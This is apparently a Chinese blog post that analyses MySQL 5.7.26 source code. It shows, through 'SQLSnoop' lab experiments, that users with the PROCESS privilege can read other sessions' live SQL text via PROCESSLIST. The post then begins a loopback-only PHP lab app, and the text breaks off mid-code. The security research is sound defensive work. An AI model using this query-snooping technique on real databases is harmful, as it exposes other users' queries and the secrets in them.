+<h3 id="SQL-文本重置机制"><a href="#SQL-文本重置机制" class="headerlink" title="SQL 文本重置机制"></a>SQL 文本重置机制</h3><p>源码：<code>sql/sql_class.h:4375</code></p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="function"><span class="type">void</span> <span class="title">reset_query</span><span class="params">()</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="comment">// LEX_CSTRING() 是一个空的临时对象（默认构造，内容全空）</span></span><br><span class="line">    <span class="built_in">set_query</span>(<span class="built_in">LEX_CSTRING</span>());</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>可以确认，<code>reset_query()</code> 并不是通过直接修改 PROCESSLIST 实现的，而是通过重置 THD 中的查询信息间接影响 INFO 字段</p>
+<h3 id="SQL-文本的设置过程"><a href="#SQL-文本的设置过程" class="headerlink" title="SQL 文本的设置过程"></a>SQL 文本的设置过程</h3><p>核心函数：<code>alloc_query()</code></p>
+<p>源码位置：<code>sql/sql_parse.cc</code></p>
+<figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">char</span> *query = <span class="built_in">static_cast</span>&lt;<span class="type">char</span>*&gt;(</span><br><span class="line">    <span class="comment">// 在 THD 的内存池上分配 packet_length + 1 字节。多出的 1 字节是给 \0 留的（C 字符串要以 \0 结尾）</span></span><br><span class="line">    <span class="comment">// 用 THD 内存池的好处是不用手动释放，语句执行结束时整块内存自动回收</span></span><br><span class="line">    thd-&gt;<span class="built_in">alloc</span>(packet_length + <span class="number">1</span>)</span><br><span class="line">);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 分配失败（内存不够），返回 TRUE 表示出错</span></span><br><span class="line"><span class="keyword">if</span> (!query)</span><br><span class="line">    <span class="keyword">return</span> TRUE;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 把网络包里的原始内容拷贝过来（因为 packet 会在后续处理中被覆盖），并手动补上 \0 结尾，变成标准的 C 字符串</span></span><br><span class="line"><span class="built_in">memcpy</span>(query, packet, packet_length);</span><br><span class="line">query[packet_length] = <span class="string">&#x27;\0&#x27;</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 调用前面讲过的 set_query()：加锁写入 m_query_string，这样 SHOW PROCESSLIST 就能看到这条语句了</span></span><br><span class="line">thd-&gt;<span class="built_in">set_query</span>(query, packet_length);</span><br></pre></td></tr></table></figure>
+
+<p>把 SQL 包拷一份到 THD 内存池，补上结尾符，再通过 <code>set_query()</code> 设置为“当前正在执行的语句”</p>
+<p>可以确定，MySQL 会在查询请求处理过程中建立查询文本缓冲区，并通过 THD 对象维护对应的查询信息</p>
+<h3 id="SQL-文本的清理过程"><a href="#SQL-文本的清理过程" class="headerlink" title="SQL 文本的清理过程"></a>SQL 文本的清理过程</h3><figure class="highlight c++"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 把线程阶段设为 stage_cleaning_up，PROCESSLIST 的 State 列就会显示 Cleaning up</span></span><br><span class="line"><span class="built_in">THD_STAGE_INFO</span>(thd, stage_cleaning_up);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 清空“当前 SQL”</span></span><br><span class="line">thd-&gt;<span class="built_in">reset_query</span>();</span><br><span class="line"></span><br><span class="line"><span class="comment">// 把命令类型设为 COM_SLEEP（睡眠/空闲），PROCESSLIST 的 Command 列就显示 Sleep</span></span><br><span class="line">thd-&gt;<span class="built_in">set_command</span>(COM_SLEEP);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 清掉过程信息指针</span></span><br><span class="line">thd-&gt;proc_info = <span class="number">0</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 标记当前 SQL 命令处理结束</span></span><br><span class="line">thd-&gt;lex-&gt;sql_command = SQLCOM_END;</span><br></pre></td></tr></table></figure>
+
+<h3 id="SQL-文本生命周期"><a href="#SQL-文本生命周期" class="headerlink" title="SQL 文本生命周期"></a>SQL 文本生命周期</h3><p><img src="https://pic1.imgdb.cn/i/035Jnha9x33Sk7wryQpgjR.png" alt="pasted_1798048555900_qo5uej.png"></p>
+<p>通过对 MySQL 5.7.26 源码的分析，发现 SQL 文本由 <code>alloc_query()</code> 负责分配缓冲区并复制查询内容，随后通过 <code>THD::set_query()</code> 将查询信息关联至 <code>m_query_string</code></p>
+<p>当客户端查询 <code>INFORMATION_SCHEMA.PROCESSLIST</code> 时，MySQL 通过系统表的数据填充机制获取符合访问控制条件的会话信息，并将其中维护的查询文本转换为 INFO 字段</p>
+<p>在正常命令处理结束后，MySQL 调用 <code>THD::reset_query()</code> 重置查询信息，并通过 <code>set_command(COM_SLEEP)</code> 将连接转换为空闲状态</p>
+<p>上述源码与实验现象相互印证，证明了 MySQL 运行时查询信息具有独立于持久化业务数据的生命周期</p>
+<h2 id="SQLSnoop-概念验证实验"><a href="#SQLSnoop-概念验证实验" class="headerlink" title="SQLSnoop 概念验证实验"></a>SQLSnoop 概念验证实验</h2><p>本次实验的目标是验证：<strong>即使业务表仅保存测试数据的哈希值，其原始测试字符串仍可能出现在当前 SQL 的运行时监控信息中</strong></p>
+<h3 id="创建实验数据表"><a href="#创建实验数据表" class="headerlink" title="创建实验数据表"></a>创建实验数据表</h3><figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">CREATE</span> DATABASE IF <span class="keyword">NOT</span> <span class="keyword">EXISTS</span> sqlsnoop_lab;</span><br><span class="line"></span><br><span class="line">USE sqlsnoop_lab;</span><br><span class="line"></span><br><span class="line"><span class="keyword">CREATE TABLE</span> IF <span class="keyword">NOT</span> <span class="keyword">EXISTS</span> poc_records (</span><br><span class="line">    id <span class="type">INT</span> <span class="keyword">PRIMARY KEY</span> AUTO_INCREMENT,</span><br><span class="line">    data_hash <span class="type">CHAR</span>(<span class="number">64</span>) <span class="keyword">NOT NULL</span>,</span><br><span class="line">    marker_visible TINYINT <span class="keyword">NOT NULL</span></span><br><span class="line">);</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>字段</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>data_hash</td>
+<td>存储测试数据的哈希结果</td>
+</tr>
+<tr>
+<td>marker_visible</td>
+<td>记录测试标记是否出现在当前会话的查询文本中</td>
+</tr>
+</tbody></table>
+<h3 id="最小化验证"><a href="#最小化验证" class="headerlink" title="最小化验证"></a>最小化验证</h3><p>我们使用固定的合成实验标记 <code>LAB_MARKER_001</code>，在同一会话中完成哈希计算及自身 SQL 文本的可见性判断</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">INSERT INTO</span> poc_records (data_hash, marker_visible)</span><br><span class="line"><span class="keyword">SELECT</span></span><br><span class="line">    SHA2(<span class="string">&#x27;LAB_MARKER_001&#x27;</span>, <span class="number">256</span>),</span><br><span class="line">    LOCATE(CONCAT(<span class="string">&#x27;LAB_MARKER_&#x27;</span>, <span class="string">&#x27;001&#x27;</span>), INFO) <span class="operator">&gt;</span> <span class="number">0</span></span><br><span class="line"><span class="keyword">FROM</span> information_schema.PROCESSLIST</span><br><span class="line"><span class="keyword">WHERE</span> ID <span class="operator">=</span> CONNECTION_ID();</span><br></pre></td></tr></table></figure>
+
+<p>这里通过 <code>CONCAT()</code> 拼接检测字符串，是为了避免检测表达式自身包含完整的测试标记而干扰实验判断</p>
+<ul>
+<li><p><code>CONCAT(&#39;LAB_MARKER_&#39;, &#39;001&#39;)</code>：把两段拼起来 → <code>LAB_MARKER_001</code></p>
+</li>
+<li><p><code>LOCATE(&#39;LAB_MARKER_001&#39;, INFO)</code>：在一大段文本 <code>INFO</code> 里找 <code>LAB_MARKER_001</code> 出现在第几个位置，没找到 → 返回 0</p>
+</li>
+</ul>
+<p><img src="https://pic1.imgdb.cn/i/035Jo6NHZhVu48LRDBEu3T.png" alt="pasted_1798049533501_g9bypo.png"></p>
+<p><img src="https://pic1.imgdb.cn/i/035Jo7FWdWmOQVC9XSEz1e.png" alt="pasted_1798049568312_afz95h.png"></p>
+<h2 id="不同数据库账户的会话隔离实验"><a href="#不同数据库账户的会话隔离实验" class="headerlink" title="不同数据库账户的会话隔离实验"></a>不同数据库账户的会话隔离实验</h2><p>之前的 PoC 使用单个数据库会话。现在引入不同的数据库身份</p>
+<h3 id="创建两个独立实验账户"><a href="#创建两个独立实验账户" class="headerlink" title="创建两个独立实验账户"></a>创建两个独立实验账户</h3><p>当前不赋予两个账户 PROCESS 权限，也不赋予业务数据库管理权限</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">CREATE</span> <span class="keyword">USER</span> <span class="string">&#x27;lab_session_a&#x27;</span>@<span class="string">&#x27;localhost&#x27;</span></span><br><span class="line">IDENTIFIED <span class="keyword">BY</span> <span class="string">&#x27;ReplaceWithUniqueLabPasswordA&#x27;</span>;</span><br><span class="line"></span><br><span class="line"><span class="keyword">CREATE</span> <span class="keyword">USER</span> <span class="string">&#x27;lab_session_b&#x27;</span>@<span class="string">&#x27;localhost&#x27;</span></span><br><span class="line">IDENTIFIED <span class="keyword">BY</span> <span class="string">&#x27;ReplaceWithUniqueLabPasswordB&#x27;</span>;</span><br></pre></td></tr></table></figure>
+
+<h3 id="打开终端-A"><a href="#打开终端-A" class="headerlink" title="打开终端 A"></a>打开终端 A</h3><p><img src="https://pic1.imgdb.cn/i/035JoGROVBB80HdwPvnqWc.png" alt="pasted_1798049930848_qra6qv.png"></p>
+<h3 id="打开终端-B"><a href="#打开终端-B" class="headerlink" title="打开终端 B"></a>打开终端 B</h3><p><img src="https://pic1.imgdb.cn/i/035JoGr1oiOkewCp2AjLo1.png" alt="pasted_1798049947006_vcnsl8.png"></p>
+<p>随后验证自身会话是否可见</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="built_in">COUNT</span>(<span class="operator">*</span>) <span class="keyword">AS</span> own_session_visible</span><br><span class="line"><span class="keyword">FROM</span> information_schema.PROCESSLIST</span><br><span class="line"><span class="keyword">WHERE</span> ID <span class="operator">=</span> CONNECTION_ID();</span><br></pre></td></tr></table></figure>
+
+<p>再验证终端 A 的记录是否处于其可见范围</p>
+<p><img src="https://pic1.imgdb.cn/i/035JoJITCC7jKXWTpltj0x.png" alt="pasted_1798050043157_5588jv.png"></p>
+<p>最后，在 root 会话下仅检查终端 A 是否仍然存在</p>
+<p><img src="https://pic1.imgdb.cn/i/035JoLAAf2oET1Kire4Qbm.png" alt="pasted_1798050116681_b4lor1.png"></p>
+<h2 id="PROCESS-权限对运行时信息可见性的影响实验"><a href="#PROCESS-权限对运行时信息可见性的影响实验" class="headerlink" title="PROCESS 权限对运行时信息可见性的影响实验"></a>PROCESS 权限对运行时信息可见性的影响实验</h2><p>前一阶段比较了不同账户的会话隔离，本次进一步控制实验变量，只改变专用监控账户的 PROCESS 权限，观察结果是否发生变化</p>
+<h3 id="创建专用监控账户"><a href="#创建专用监控账户" class="headerlink" title="创建专用监控账户"></a>创建专用监控账户</h3><figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">CREATE</span> <span class="keyword">USER</span> <span class="string">&#x27;lab_monitor&#x27;</span>@<span class="string">&#x27;localhost&#x27;</span></span><br><span class="line">IDENTIFIED <span class="keyword">BY</span> <span class="string">&#x27;ReplaceWithUniqueMonitorPassword&#x27;</span>;</span><br></pre></td></tr></table></figure>
+
+<h3 id="实验组-A：未授予-PROCESS-权限"><a href="#实验组-A：未授予-PROCESS-权限" class="headerlink" title="实验组 A：未授予 PROCESS 权限"></a>实验组 A：未授予 PROCESS 权限</h3><p>登录专用监控账户，检查测试会话的记录是否可见</p>
+<p><img src="https://pic1.imgdb.cn/i/035JoQiyXE6TwvBiPzHgHT.png" alt="pasted_1798050335929_8r7nas.png"></p>
+<h3 id="实验组-B：授予监控权限"><a href="#实验组-B：授予监控权限" class="headerlink" title="实验组 B：授予监控权限"></a>实验组 B：授予监控权限</h3><p>返回 root 终端</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">GRANT</span> PROCESS <span class="keyword">ON</span> <span class="operator">*</span>.<span class="operator">*</span></span><br><span class="line"><span class="keyword">TO</span> <span class="string">&#x27;lab_monitor&#x27;</span>@<span class="string">&#x27;localhost&#x27;</span>;</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://pic1.imgdb.cn/i/035JoScDQtulJpIz87dl8i.png" alt="pasted_1798050410740_n8xxqr.png"></p>
+<h3 id="实验结论-2"><a href="#实验结论-2" class="headerlink" title="实验结论"></a>实验结论</h3><p>无 PROCESS 权限时，<code>INFORMATION_SCHEMA.PROCESSLIST</code> 只返回其他连接 ID 而将 INFO 置为 NULL、performance_schema 亦无 SELECT 权限被拒，跨会话 SQL 文本截获被阻断，证明 PROCESS 权限是 SQLSnoop 攻击链的硬前提，最小权限原则有效</p>
+<h2 id="搭建-PHP-MySQL-实际业务实验环境"><a href="#搭建-PHP-MySQL-实际业务实验环境" class="headerlink" title="搭建 PHP + MySQL 实际业务实验环境"></a>搭建 PHP + MySQL 实际业务实验环境</h2><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br><span class="line">118</span><br><span class="line">119</span><br><span class="line">120</span><br><span class="line">121</span><br><span class="line">122</span><br><span class="line">123</span><br><span class="line">124</span><br><span class="line">125</span><br><span class="line">126</span><br><span class="line">127</span><br><span class="line">128</span><br><span class="line">129</span><br><span class="line">130</span><br><span class="line">131</span><br><span class="line">132</span><br><span class="line">133</span><br><span class="line">134</span><br><span class="line">135</span><br><span class="line">136</span><br><span class="line">137</span><br><span class="line">138</span><br><span class="line">139</span><br><span class="line">140</span><br><span class="line">141</span><br><span class="line">142</span><br><span class="line">143</span><br><span class="line">144</span><br><span class="line">145</span><br><span class="line">146</span><br><span class="line">147</span><br><span class="line">148</span><br><span class="line">149</span><br><span class="line">150</span><br><span class="line">151</span><br><span class="line">152</span><br><span class="line">153</span><br><span class="line">154</span><br><span class="line">155</span><br><span class="line">156</span><br><span class="line">157</span><br><span class="line">158</span><br><span class="line">159</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="keyword">declare</span>(strict_types=<span class="number">1</span>);</span><br><span class="line"></span><br><span class="line"><span class="comment">// Local phpStudy lab only. Do not reuse this disposable DB account or password.</span></span><br><span class="line"><span class="comment">// Run the following once as a local MySQL administrator (not via this page):</span></span><br><span class="line"><span class="comment">// CREATE DATABASE IF NOT EXISTS sqlsnoop_lab CHARACTER SET utf8mb4;</span></span><br><span class="line"><span class="comment">// CREATE TABLE IF NOT EXISTS sqlsnoop_lab.level4_users (id INT UNSIGNED NOT NULL AUTO_INCREMENT PRIMARY KEY, username VARCHAR(32) NOT NULL UNIQUE, password_hash VARCHAR(255) NOT NULL, created_at TIMESTAMP NOT NULL DEFAULT CURRENT_TIMESTAMP) ENGINE=InnoDB;</span></span><br><span class="line"><span class="comment">// CREATE USER &#x27;level4_web_local&#x27;@&#x27;127.0.0.1&#x27; IDENTIFIED BY &#x27;LabOnly_2ab29d2bd4bfe8752d!7&#x27;;</span></span><br><span class="line"><span class="comment">// GRANT SELECT, INSERT ON sqlsnoop_lab.level4_users TO &#x27;level4_web_local&#x27;@&#x27;127.0.0.1&#x27;;</span></span><br><span class="line"><span class="keyword">if</span> (!<span class="title function_ invoke__">in_array</span>(<span class="variable">$_SERVER</span>[<span class="string">&#x27;REMOTE_ADDR&#x27;</span>] ?? <span class="string">&#x27;&#x27;</span>, [<span class="string">&#x27;127.0.0.1&#x27;</span>, <span class="string">&#x27;::1&#x27;</span>], <span class="literal">true</span>)</span><br><span class="line">    || !<span class="title function_ invoke__">preg_match</span>(<span class="string">&#x27;/\A(?:localhost|127\.0\.0\.1|\[::1\])(?::[0-9]&#123;1,5&#125;)?\z/i&#x27;</span>, <span class="variable">$_SERVER</span>[<span class="string">&#x27;HTTP_HOST&#x27;</span>] ?? <span class="string">&#x27;&#x27;</span>)) &#123;</span><br><span class="line">    <span class="title function_ invoke__">http_response_code</span>(<span class="number">403</span>);</span><br><span class="line">    <span class="keyword">exit</span>(<span class="string">&#x27;Local lab only.&#x27;</span>);</span><br><span class="line">&#125;</span><br><span class="line"><span class="title function_ invoke__">session_name</span>(<span class="string">&#x27;SQLSNOOPL4SID&#x27;</span>);</span><br><span class="line"><span class="title function_ invoke__">ini_set</span>(<span class="string">&#x27;display_errors&#x27;</span>, <span class="string">&#x27;0&#x27;</span>);</span><br><span class="line"><span class="title function_ invoke__">ini_set</span>(<span class="string">&#x27;session.use_strict_mode&#x27;</span>, <span class="string">&#x27;1&#x27;</span>);</span><br><span class="line"><span class="title function_ invoke__">session_set_cookie_params</span>([<span class="string">&#x27;httponly&#x27;</span> =&gt; <span class="literal">true</span>, <span class="string">&#x27;samesite&#x27;</span> =&gt; <span class="string">&#x27;Strict&#x27;</span>, <span class="string">&#x27;secure&#x27;</span> =&gt; <span class="literal">false</span>]);</span><br><span class="line"><span class="title function_ invoke__">session_start</span>();</span><br><span class="line"><span class="title function_ invoke__">header</span>(<span class="string">&#x27;Cache-Control: no-store&#x27;</span>);</span><br><span class="line"><span class="title function_ invoke__">header</span>(<span class="string">&#x27;X-Content-Type-Options: nosniff&#x27;</span>);</span><br><span class="line"><span class="title function_ invoke__">header</span>(<span class="string">&#x27;X-Frame-Options: DENY&#x27;</span>);</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">function</span> <span class="title">h</span>(<span class="params"><span class="keyword">string</span> <span class="variable">$value</span></span>): <span class="title">string</span> </span>&#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="title function_ invoke__">htmlspecialchars</span>(<span class="variable">$value</span>, ENT_QUOTES | ENT_SUBSTITUTE, <span class="string">&#x27;UTF-8&#x27;</span>);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (!<span class="keyword">isset</span>(<span class="variable">$_SESSION</span>[<span class="string">&#x27;csrf&#x27;</span>])) &#123;</span><br><span class="line">    <span class="variable">$_SESSION</span>[<span class="string">&#x27;csrf&#x27;</span>] = <span class="title function_ invoke__">bin2hex</span>(<span class="title function_ invoke__">random_bytes</span>(<span class="number">32</span>));</span><br><span class="line">&#125;</span><br><span class="line"><span class="variable">$message</span> = <span class="string">&#x27;&#x27;</span>;</span><br><span class="line"><span class="variable">$ok</span> = <span class="literal">false</span>;</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (<span class="variable">$_SERVER</span>[<span class="string">&#x27;REQUEST_METHOD&#x27;</span>] === <span class="string">&#x27;POST&#x27;</span>) &#123;</span><br><span class="line">    <span class="variable">$action</span> = <span class="variable">$_POST</span>[<span class="string">&#x27;action&#x27;</span>] ?? <span class="string">&#x27;&#x27;</span>;</span><br><span class="line">    <span class="variable">$token</span> = <span class="variable">$_POST</span>[<span class="string">&#x27;csrf&#x27;</span>] ?? <span class="string">&#x27;&#x27;</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (!<span class="title function_ invoke__">is_string</span>(<span class="variable">$token</span>) || !<span class="title function_ invoke__">hash_equals</span>(<span class="variable">$_SESSION</span>[<span class="string">&#x27;csrf&#x27;</span>], <span class="variable">$token</span>)) &#123;</span><br><span class="line">        <span class="title function_ invoke__">http_response_code</span>(<span class="number">400</span>);</span><br><span class="line">        <span class="variable">$message</span> = <span class="string">&#x27;请求校验失败，请刷新后重试。&#x27;</span>;</span><br><span class="line">    &#125; <span class="keyword">elseif</span> (<span class="variable">$action</span> === <span class="string">&#x27;logout&#x27;</span>) &#123;</span><br><span class="line">        <span class="keyword">unset</span>(<span class="variable">$_SESSION</span>[<span class="string">&#x27;user&#x27;</span>]);</span><br><span class="line">        <span class="title function_ invoke__">session_regenerate_id</span>(<span class="literal">true</span>);</span><br><span class="line">        <span class="variable">$_SESSION</span>[<span class="string">&#x27;csrf&#x27;</span>] = <span class="title function_ invoke__">bin2hex</span>(<span class="title function_ invoke__">random_bytes</span>(<span class="number">32</span>));</span><br><span class="line">        <span class="variable">$message</span> = <span class="string">&#x27;已退出登录。&#x27;</span>;</span><br><span class="line">        <span class="variable">$ok</span> = <span class="literal">true</span>;</span><br><span class="line">    &#125; <span class="keyword">elseif</span> (<span class="variable">$action</span> === <span class="string">&#x27;register&#x27;</span> || <span class="variable">$action</span> === <span class="string">&#x27;login&#x27;</span>) &#123;</span><br><span class="line">        <span class="variable">$username</span> = <span class="variable">$_POST</span>[<span class="string">&#x27;username&#x27;</span>] ?? <span class="string">&#x27;&#x27;</span>;</span><br><span class="line">        <span class="variable">$password</span> = <span class="variable">$_POST</span>[<span class="string">&#x27;password&#x27;</span>] ?? <span class="string">&#x27;&#x27;</span>;</span><br><span class="line">        <span class="comment">// Only fictional accounts for this lab. Limit bytes for bcrypt compatibility.</span></span><br><span class="line">        <span class="keyword">if</span> (!<span class="title function_ invoke__">is_string</span>(<span class="variable">$username</span>) || !<span class="title function_ invoke__">is_string</span>(<span class="variable">$password</span>) ||</span><br><span class="line">            !<span class="title function_ invoke__">preg_match</span>(<span class="string">&#x27;/\A[a-zA-Z0-9_]&#123;3,32&#125;\z/&#x27;</span>, <span class="variable">$username</span>) ||</span><br><span class="line">            <span class="title function_ invoke__">strlen</span>(<span class="variable">$password</span>) &lt; <span class="number">12</span> || <span class="title function_ invoke__">strlen</span>(<span class="variable">$password</span>) &gt; <span class="number">64</span> ||</span><br><span class="line">            <span class="title function_ invoke__">strpos</span>(<span class="variable">$password</span>, <span class="string">&quot;\0&quot;</span>) !== <span class="literal">false</span>) &#123;</span><br><span class="line">            <span class="variable">$message</span> = <span class="string">&#x27;使用 3–32 位字母、数字或下划线的测试用户名及 12–64 字节测试密码。&#x27;</span>;</span><br><span class="line">        &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">            <span class="keyword">try</span> &#123;</span><br><span class="line">                <span class="variable">$dbPassword</span> = <span class="string">&#x27;LabOnly_2ab29d2bd4bfe8752d!7&#x27;</span>; <span class="comment">// Disposable loopback-only lab credential.</span></span><br><span class="line"></span><br><span class="line">                <span class="variable">$pdo</span> = <span class="keyword">new</span> <span class="title function_ invoke__">PDO</span>(</span><br><span class="line">                    <span class="string">&#x27;mysql:host=127.0.0.1;port=3306;dbname=sqlsnoop_lab;charset=utf8mb4&#x27;</span>,</span><br><span class="line">                    <span class="string">&#x27;level4_web_local&#x27;</span>,</span><br><span class="line">                    <span class="variable">$dbPassword</span>,</span><br><span class="line">                    [</span><br><span class="line">                        PDO::<span class="variable constant_">ATTR_ERRMODE</span> =&gt; PDO::<span class="variable constant_">ERRMODE_EXCEPTION</span>,</span><br><span class="line">                        PDO::<span class="variable constant_">ATTR_DEFAULT_FETCH_MODE</span> =&gt; PDO::<span class="variable constant_">FETCH_ASSOC</span>,</span><br><span class="line">                        PDO::<span class="variable constant_">ATTR_EMULATE_PREPARES</span> =&gt; <span class="literal">false</span></span><br><span class="line">                    ]</span><br><span class="line">                );</span><br><span class="line"></span><br><span class="line">                <span class="keyword">if</span> (<span class="variable">$action</span> === <span class="string">&#x27;register&#x27;</span>) &#123;</span><br><span class="line">                    <span class="variable">$hash</span> = <span class="title function_ invoke__">password_hash</span>(<span class="variable">$password</span>, PASSWORD_DEFAULT);</span><br><span class="line">                    <span class="keyword">if</span> (<span class="variable">$hash</span> === <span class="literal">false</span>) &#123;</span><br><span class="line">                        <span class="keyword">throw</span> <span class="keyword">new</span> <span class="built_in">RuntimeException</span>(<span class="string">&#x27;Hashing failed&#x27;</span>);</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="variable">$stmt</span> = <span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">prepare</span>(</span><br><span class="line">                        <span class="string">&#x27;INSERT INTO level4_users (username, password_hash) VALUES (?, ?)&#x27;</span></span><br><span class="line">                    );</span><br><span class="line">                    <span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">execute</span>([<span class="variable">$username</span>, <span class="variable">$hash</span>]);</span><br><span class="line">                    <span class="variable">$message</span> = <span class="string">&#x27;测试账户注册成功。&#x27;</span>;</span><br><span class="line">                    <span class="variable">$ok</span> = <span class="literal">true</span>;</span><br><span class="line">                &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                    <span class="variable">$stmt</span> = <span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">prepare</span>(</span><br><span class="line">                        <span class="string">&#x27;SELECT id, username, password_hash FROM level4_users WHERE username = ? LIMIT 1&#x27;</span></span><br><span class="line">                    );</span><br><span class="line">                    <span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">execute</span>([<span class="variable">$username</span>]);</span><br><span class="line">                    <span class="variable">$row</span> = <span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">fetch</span>();</span><br><span class="line"></span><br><span class="line">                    <span class="keyword">if</span> (<span class="variable">$row</span> &amp;&amp; <span class="title function_ invoke__">password_verify</span>(<span class="variable">$password</span>, <span class="variable">$row</span>[<span class="string">&#x27;password_hash&#x27;</span>])) &#123;</span><br><span class="line">                        <span class="title function_ invoke__">session_regenerate_id</span>(<span class="literal">true</span>);</span><br><span class="line">                        <span class="variable">$_SESSION</span>[<span class="string">&#x27;user&#x27;</span>] = <span class="variable">$row</span>[<span class="string">&#x27;username&#x27;</span>];</span><br><span class="line">                        <span class="variable">$_SESSION</span>[<span class="string">&#x27;csrf&#x27;</span>] = <span class="title function_ invoke__">bin2hex</span>(<span class="title function_ invoke__">random_bytes</span>(<span class="number">32</span>));</span><br><span class="line">                        <span 